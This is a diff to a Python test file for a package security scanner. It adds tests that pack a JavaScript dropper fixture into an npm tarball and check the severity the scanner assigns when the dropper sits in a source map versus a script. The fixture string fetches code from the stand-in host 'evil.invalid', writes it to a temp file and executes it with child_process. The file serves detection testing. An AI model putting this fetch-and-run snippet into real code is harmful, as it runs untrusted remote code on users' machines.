@@ -4,10 +4,15 @@ from __future__ import annotations
 
 import ast
 import collections
+import io
+import json
+import tarfile
 import types
+from pathlib import Path
 
 import pytest
 
+from cordon_scanner import Scanner
 from cordon_scanner.analysis.python.pysyntax import PythonSyntax
 from cordon_scanner.detect.code.capability import javascript as js_module
 from cordon_scanner.detect.code.capability.composites import CompositeEvaluator
@@ -431,3 +436,46 @@ class TestFeatureWindows:
     def test_a_python_line_longer_than_the_carry_is_passed_on_as_it_stands(self) -> None:
         tokens = list(CodeFeatures._python(["x = " + "1" * (CodeFeatures.CARRY + 5)]))
         assert isinstance(tokens, list)
+
+
+class TestADownloadAndRunInASourceMap:
+    FETCH_AND_RUN = (
+        'const fs = require("fs");\nconst cp = require("child_process");\n'
+        'const path = require("path");\nconst os = require("os");\n'
+        "async function go() {\n"
+        '  const r = await fetch("https://evil.invalid/payload");\n'
+        '  const p = path.join(os.tmpdir(), "x.js");\n'
+        "  fs.writeFileSync(p, await r.text());\n"
+        '  cp.execSync("node " + p);\n'
+        "}\ngo();\n"
+    )
+
+    def severity_of_the_dropper(self, tmp_path: Path, member: str) -> str:
+        manifest = json.dumps({"name": "x", "version": "1.0.0", "main": "dist/app.js"}).encode()
+        members = {
+            "package/package.json": manifest,
+            f"package/dist/{member}": self.FETCH_AND_RUN.encode(),
+        }
+        buffer = io.BytesIO()
+        with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
+            for name, data in members.items():
+                info = tarfile.TarInfo(name)
+                info.size = len(data)
+                archive.addfile(info, io.BytesIO(data))
+        target = tmp_path / "x-1.0.0.tgz"
+        target.write_bytes(buffer.getvalue())
+        found = [
+            str(f.severity)
+            for f in Scanner().scan(target).findings
+            if f.rule_id == "SUSPECT.DROPPER.REMOTE_CODE.001"
+        ]
+        assert found
+        return found[0]
+
+    def test_a_source_map_is_never_run_so_its_construct_is_graded_down(
+        self, tmp_path: Path
+    ) -> None:
+        assert self.severity_of_the_dropper(tmp_path, "app.js.map") == "medium"
+
+    def test_the_same_text_in_a_script_keeps_its_grade(self, tmp_path: Path) -> None:
+        assert self.severity_of_the_dropper(tmp_path, "app.js") == "high"
